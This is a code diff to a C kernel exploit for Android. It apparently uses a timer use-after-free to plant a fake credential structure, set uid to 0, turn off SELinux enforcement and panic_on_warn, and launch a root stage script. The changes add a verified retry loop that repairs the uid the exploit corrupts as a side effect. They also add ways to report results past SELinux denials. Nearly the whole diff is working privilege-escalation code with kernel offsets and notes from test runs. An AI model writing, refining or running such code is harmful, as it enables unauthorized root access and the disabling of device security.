@@ -71,6 +71,9 @@
 #define NTIMERS 4096
 #define VICTIM_IDX 2048
 #define PREFILL_TIMERS 4096
+/* How many verified repair rounds the fake stage may spend before it settles
+ * for an honest failure (child and parent count the same rounds in lock-step). */
+#define UID_VERIFY_ROUNDS 6
 #define VMA_COUNT 50000
 #define HELPER_STACK (1 << 20)
 #define LOCKERS 3
@@ -208,6 +211,19 @@ static int g_kill_dump;
  * so three attempts leave an ~8.5 % miss per stage and ~30 % per chain;
  * eight leaves <0.2 % per stage.  Env TIMER_STAGE_ATTEMPTS overrides. */
 static int g_stage_attempts = 8;
+/*
+ * The fake-cred install's
+ * rb-erase collateral writes the write-target's low word into cred->uid, and
+ * on 6.6 the one blind zero write meant to repair it is a coin flip (the same
+ * plant that the SELinux byte's readback shows missing).  A dirty uid cannot
+ * run the stage: the exec keeps euid=0 but the process loses the credential's
+ * authority (measured: every write denied, sgpatch rc=1).  The child cannot
+ * repair itself — setresuid puts the old fake cred, and __put_cred frees that
+ * page into cred_jar (it panicked the CN unit, 2026-11-29) — so the repair is
+ * retried from the parent:
+ *   TIMER_UID_FIX_TRIES=N  repeat the uid repair N times (default 1)
+ *   TIMER_SKIP_UID_FIX=1   skip the repair entirely (diagnostic: dirty uid)
+ */
 /*
  * Runtime CPU layout (R3b.1).  The victim's CPU carries the target, its
  * exec thread, the core_state crasher (the R3 choreography measures: the
@@ -1770,6 +1786,10 @@ static void write_ksu_script(void)
     if (!out)
         return;
     fputs(kHandoffScript, out);
+    /* The worker's identity before the module load, while SELinux is still
+     * permissive (the stage script carries the fake cred's domain). */
+    fputs("\necho \"[stage] worker uid=$(id -u) euid=$(id -ru) "
+          "ctx=$(cat /proc/self/attr/current 2>&1)\"\n", out);
     fputs("\nhandoff_run\n", out);
     fclose(out);
     (void)chmod(HANDOFF_SCRIPT_PATH, 0755);
@@ -1792,7 +1812,7 @@ static int read_panic_on_warn(void)
 }
 
 /* Readable from the shell domain; 0 means in permissive mode. */
-static int read_enforce(void)
+static int read_enforce_quiet(void)
 {
     FILE *f = fopen("/sys/fs/selinux/enforce", "r");
     int value = -1;
@@ -1803,6 +1823,13 @@ static int read_enforce(void)
             value = -1;
         fclose(f);
     }
+    return value;
+}
+
+static int read_enforce(void)
+{
+    int value = read_enforce_quiet();
+
     logf("[ksu] selinux enforce=%d\n", value);
     return value;
 }
@@ -2957,6 +2984,100 @@ static int wait_child_main(const char *mode, int wake_fd)
     }
     else if (read(3, &ch, 1) != 1)
         _exit(131);
+    /*
+     * The fake path verifies the parent's
+     * uid repair before it commits to the worker.  The repair is an
+     * unverified plant and a coin flip on 6.6; the child reports after each
+     * attempt and blocks for another, so the parent replants only when the
+     * uid is still dirty.  This report is the one readback the plant cannot
+     * give, and it is the retry decision.
+     *
+     * A dirty uid cannot run the stage: with euid=0 and the dirtied uid the
+     * worker execs but loses the credential's authority (every write denied,
+     * sgpatch rc=1), and the child cannot repair itself (setresuid puts the
+     * fake page -> __put_cred frees it -> panic, measured 2026-11-29).
+     */
+    if (!strcmp(mode, "fake"))
+    {
+        int round = 0;
+
+        for (;;)
+        {
+            memset(&rep, 0, sizeof(rep));
+            rep.magic = CHILD_MAGIC;
+            rep.uid = (int)syscall(SYS_getuid);
+            rep.euid = (int)syscall(SYS_geteuid);
+            logf("[child] verify round=%d uid=%d euid=%d\n", round, rep.uid,
+                 rep.euid);
+            if (write(4, &rep, sizeof(rep)) != (ssize_t)sizeof(rep))
+                _exit(132);
+            if (rep.uid == 0)
+                break;
+            if (round + 1 >= UID_VERIFY_ROUNDS)
+                break;
+            /* The next byte is the parent's replant, or EOF when it gave up. */
+            if (read(3, &ch, 1) != 1)
+                _exit(131);
+            round++;
+        }
+        close(3);
+        if (rep.uid != 0)
+        {
+            logf("[-] child uid is not 0 after %d round(s): cred write did "
+                 "not land\n", round + 1);
+            _exit(3);
+        }
+        close(4);
+        {
+            char *const envp[] = {
+                (char *)"PATH=/system/bin:/system/xbin:/sbin:/vendor/bin",
+                (char *)"HOME=/", (char *)"TMPDIR=/data/local/tmp",
+                (char *)"ANDROID_DATA=/data", (char *)"ANDROID_ROOT=/system",
+                NULL};
+            int st = 0;
+            pid_t w;
+
+            logf("[fake] child uid=%d euid=%d; forking worker\n",
+                 rep.uid, rep.euid);
+            w = fork();
+            if (w == 0)
+            {
+                char *const av[] = {(char *)"sh",
+                                    (char *)"/data/local/tmp/ksu_stage.sh",
+                                    NULL};
+
+                execve("/system/bin/sh", av, envp);
+                _exit(127);
+            }
+            if (w > 0)
+                waitpid(w, &st, 0);
+            {
+                /*
+                 * The stage's own post-restore lines are SELinux-denied on
+                 * this path (the fake-cred SID is checked as u:r:kernel:s0),
+                 * so this process's report is carried in its exit code,
+                 * which no LSM check can deny:
+                 *   bit 7  the fd-1 probe write failed (the stage's stdout
+                 *          after the restore was denied)
+                 *   bit 6  the worker was killed; low 5 bits = its signal
+                 *   else   the low 6 bits = the worker's exit code
+                 * The parent (shell domain) decodes and logs it.
+                 */
+                ssize_t p;
+                int perr = 0;
+                int wsig = WIFSIGNALED(st) ? (WTERMSIG(st) & 0x1f) : 0;
+                int wcode = WIFEXITED(st) ? (WEXITSTATUS(st) & 0x3f) : 0;
+
+                errno = 0;
+                p = write(1, "\n", 1);
+                if (p != 1)
+                    perr = errno;
+                logf("[fake] worker exit=%#x fd1=%zd errno=%d\n", st, p,
+                     perr);
+                _exit((perr ? 0x80 : 0) | (wsig ? 0x40 | wsig : wcode));
+            }
+        }
+    }
     close(3);
 
     memset(&rep, 0, sizeof(rep));
@@ -2971,35 +3092,6 @@ static int wait_child_main(const char *mode, int wake_fd)
         close(4);
         logf("[-] child uid is not 0: cred write did not land\n");
         _exit(3);
-    }
-
-    if (!strcmp(mode, "fake"))
-    {
-        char *const envp[] = {
-            (char *)"PATH=/system/bin:/system/xbin:/sbin:/vendor/bin",
-            (char *)"HOME=/", (char *)"TMPDIR=/data/local/tmp",
-            (char *)"ANDROID_DATA=/data", (char *)"ANDROID_ROOT=/system",
-            NULL};
-        int st = 0;
-        pid_t w;
-
-        (void)write(4, &rep, sizeof(rep));
-        close(4);
-        logf("[fake] child uid=%d euid=%d; forking worker\n",
-             rep.uid, rep.euid);
-        w = fork();
-        if (w == 0)
-        {
-            char *const av[] = {(char *)"sh",
-                                (char *)"/data/local/tmp/ksu_stage.sh", NULL};
-
-            execve("/system/bin/sh", av, envp);
-            _exit(127);
-        }
-        if (w > 0)
-            waitpid(w, &st, 0);
-        logf("[fake] worker exit=%#x\n", st);
-        _exit(0);
     }
 
     /*
@@ -3416,6 +3508,8 @@ int main(int argc, char **argv)
     ensure_pool();
     ensure_raw();
 
+    unsigned long long fake_cred_a = 0; /* the verified-repair target */
+
     if (!g_fake_stage)
     {
         struct plant_res r;
@@ -3451,6 +3545,7 @@ int main(int argc, char **argv)
             park_forever("fake cred write failed");
         if (!g_slide)
             park_forever("no KASLR slide");
+        fake_cred_a = fc.A;
         logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
              SELINUX_STATE_STATIC + g_slide);
         {
@@ -3485,53 +3580,208 @@ int main(int argc, char **argv)
             if (!p_ok)
                 park_forever("panic_on_warn write failed");
         }
-        if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
-            park_forever("fake uid fix failed");
-    }
-    /* The wake is the window: no log line (a stdout write costs milliseconds)
-     * between the last cred write and the release, and none between the release
-     * and the child's next syscall. Logged after (2026-11-28, the tcp route's
-     * consumer log of the same shape lost the write on every attempt). */
-    if (g_wake_page)
-        __atomic_store_n(&g_wake_page[WAKE_GO], 1u, __ATOMIC_RELEASE);
-    if (write(go_fd, "A", 1) != 1)
-        logf("[!] child wake write failed\n");
-    close(go_fd);
-    logf("[+] cred writes landed, child released\n");
+        {
+            /* The single blind zero write is
+             * repeated N times, or skipped entirely so the child certainly
+             * reports the collateral-dirtied uid.  A nonzero/marker *value*
+             * is not writable here: the payload's second field must be NULL
+             * or a live kernel address (the marker build oopsed in the reap,
+             * 2026-11-29). */
+            int tries = 1;
+            const char *tv = getenv("TIMER_UID_FIX_TRIES");
 
-    /* 1 when the child's own report says it reached euid 0; a failed child
+            if (getenv("TIMER_SKIP_UID_FIX"))
+            {
+                logf("[+] fake_uid repair skipped (experiment)\n");
+                tries = 0;
+            }
+            else if (tv && atoi(tv) > 0)
+                tries = atoi(tv);
+            for (int t = 0; t < tries; t++)
+            {
+                if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
+                    park_forever("fake uid fix failed");
+            }
+        }
+    }
+    /* 1 when the child's own report says it reached uid 0; a failed child
      * must not print the hit marker below (2026-11-29: the CN run showed
      * "Root 已就绪" while the child had stayed uid 2000). */
     int child_rooted = 0;
+    if (g_fake_stage)
     {
-        struct child_report rep;
-        struct pollfd pf = {.fd = st_fd, .events = POLLIN};
-        ssize_t rn = -1;
+        /*
+         * Verified repair: the uid zero
+         * write is an unverified plant and a coin flip on 6.6; the child's
+         * uid is the readback, so each round replants only when the child
+         * still reports a dirty uid.  Round 0 keeps the wake window rule: no
+         * log between the last cred write and the release.
+         */
+        int round = 0;
 
-        if (poll(&pf, 1, 10000) > 0)
-            rn = read(st_fd, &rep, sizeof(rep));
-        close(st_fd);
-        if (rn == (ssize_t)sizeof(rep) && rep.magic == CHILD_MAGIC)
+        for (;;)
         {
-            logf("[+] child report uid=%d euid=%d setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
-                 rep.uid, rep.euid, rep.setuid_ret, rep.setuid_errno,
-                 rep.ruid, rep.reuid, rep.rsuid);
-            if (rep.setuid_ret != 0 || rep.reuid != 0)
-                logf("[!] child did not reach euid 0\n");
-            else
+            struct child_report rep;
+            struct pollfd pf = {.fd = st_fd, .events = POLLIN};
+            ssize_t rn = -1;
+
+            if (round == 0)
+            {
+                /* One channel only: a spin-page child never reads fd 3, so a
+                 * pipe byte written here would be the child's first "retry"
+                 * and put the rounds out of lock-step (measured, exp6). */
+                if (g_wake_page)
+                    __atomic_store_n(&g_wake_page[WAKE_GO], 1u,
+                                     __ATOMIC_RELEASE);
+                else if (write(go_fd, "A", 1) != 1)
+                    logf("[!] child wake write failed\n");
+            }
+            if (poll(&pf, 1, 10000) > 0)
+                rn = read(st_fd, &rep, sizeof(rep));
+            if (rn != (ssize_t)sizeof(rep) || rep.magic != CHILD_MAGIC)
+            {
+                logf("[!] child report missing (n=%zd)\n", rn);
+                break;
+            }
+            logf("[+] child verify round=%d uid=%d euid=%d\n", round,
+                 rep.uid, rep.euid);
+            if (rep.uid == 0)
+            {
                 child_rooted = 1;
+                break;
+            }
+            if (round + 1 >= UID_VERIFY_ROUNDS)
+                break;
+            /*
+             * The report separates the two misses.  euid != 0: the mode-2
+             * plant that points task->cred at the fake page never landed
+             * (measured 2026-11-29, exp7: uid=euid=2000 for six rounds), so
+             * redo it and then repair the uid it dirties.  euid == 0: the
+             * page is installed and only the uid repair missed.
+             */
+            if (rep.euid != 0)
+            {
+                struct plant_res r;
+
+                memset(&r, 0, sizeof(r));
+                if (stage_write(g_child_task + OFF_TASK_CRED, 2,
+                                "fake_cred_retry", raw, &r))
+                    break;
+                fake_cred_a = r.A;
+                logf("[+] fake cred retry A=%#llx\n", fake_cred_a);
+            }
+            if (stage_write(fake_cred_a + CRED_UID_OFF, 0,
+                            "fake_uid_retry", raw, NULL))
+                break;
+            if (write(go_fd, "A", 1) != 1)
+                break;
+            round++;
         }
-        else
+        close(go_fd);
+        close(st_fd);
+        logf("[+] cred writes done, child released\n");
+    }
+    else
+    {
+        /* The wake is the window: no log line (a stdout write costs
+         * milliseconds) between the last cred write and the release, and none
+         * between the release and the child's next syscall.  Logged after
+         * (2026-11-28, the tcp route's consumer log of the same shape lost the
+         * write on every attempt). */
+        if (g_wake_page)
+            __atomic_store_n(&g_wake_page[WAKE_GO], 1u, __ATOMIC_RELEASE);
+        if (write(go_fd, "A", 1) != 1)
+            logf("[!] child wake write failed\n");
+        close(go_fd);
+        logf("[+] cred writes landed, child released\n");
         {
-            logf("[!] child report missing (n=%zd)\n", rn);
+            struct child_report rep;
+            struct pollfd pf = {.fd = st_fd, .events = POLLIN};
+            ssize_t rn = -1;
+
+            if (poll(&pf, 1, 10000) > 0)
+                rn = read(st_fd, &rep, sizeof(rep));
+            close(st_fd);
+            if (rn == (ssize_t)sizeof(rep) && rep.magic == CHILD_MAGIC)
+            {
+                logf("[+] child report uid=%d euid=%d setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
+                     rep.uid, rep.euid, rep.setuid_ret, rep.setuid_errno,
+                     rep.ruid, rep.reuid, rep.rsuid);
+                if (rep.setuid_ret != 0 || rep.reuid != 0)
+                    logf("[!] child did not reach euid 0\n");
+                else
+                    child_rooted = 1;
+            }
+            else
+            {
+                logf("[!] child report missing (n=%zd)\n", rn);
+            }
         }
     }
 
+    if (g_fake_stage)
+    {
+        /* The child's SELinux context while it is still alive (SELinux is
+         * permissive here, so the read is allowed). */
+        char cp[64], cbuf[128];
+        int cfd;
+
+        snprintf(cp, sizeof cp, "/proc/%d/attr/current", C);
+        cfd = open(cp, O_RDONLY);
+        if (cfd >= 0)
+        {
+            int cn = (int)read(cfd, cbuf, sizeof(cbuf) - 1);
+
+            close(cfd);
+            if (cn > 0)
+            {
+                cbuf[cn] = 0;
+                logf("[+] child context=%s\n", cbuf);
+            }
+            else
+                logf("[+] child context read=%d errno=%d\n", cn, errno);
+        }
+        else
+            logf("[+] child context open errno=%d\n", errno);
+    }
     {
         int st = 0;
 
         if (waitpid(C, &st, 0) == C)
+        {
             logf("[+] child exit status=%#x\n", st);
+            /*
+             * Decode the child's console log (see its exit-code layout): the
+             * stage's post-restore output is denied on this path, so this
+             * line is the only place the worker's fate and the denial are
+             * visible.  Only when a worker actually ran (child_rooted).
+             */
+            if (g_fake_stage && child_rooted && WIFEXITED(st))
+            {
+                int code = WEXITSTATUS(st);
+                int denied = (code & 0x80) != 0;
+                int sig = (code & 0x40) ? (code & 0x1f) : 0;
+                int wcode = (code & 0x40) ? -1 : (code & 0x3f);
+                char wtxt[40];
+
+                if (sig)
+                    snprintf(wtxt, sizeof wtxt, "killed by signal %d", sig);
+                else
+                    snprintf(wtxt, sizeof wtxt, "exited with code %d",
+                             wcode);
+                logf("[+] stage: worker %s; stage output after the restore "
+                     "%s\n", wtxt,
+                     denied ? "was denied by SELinux"
+                            : "was written");
+            }
+        }
+    }
+    if (g_fake_stage)
+    {
+        /* The stage's own post-restore lines are denied by SELinux (the
+         * fake-cred SID is checked as u:r:kernel:s0); the parent runs in the
+         * shell domain, so it reports the authoritative state instead. */
+        logf("[+] stage tail: enforce=%d\n", read_enforce_quiet());
     }
     /* A failed child must not print the hit marker: the parked process holds
      * the page either way, but the app reads "fake cred page held" as a hit
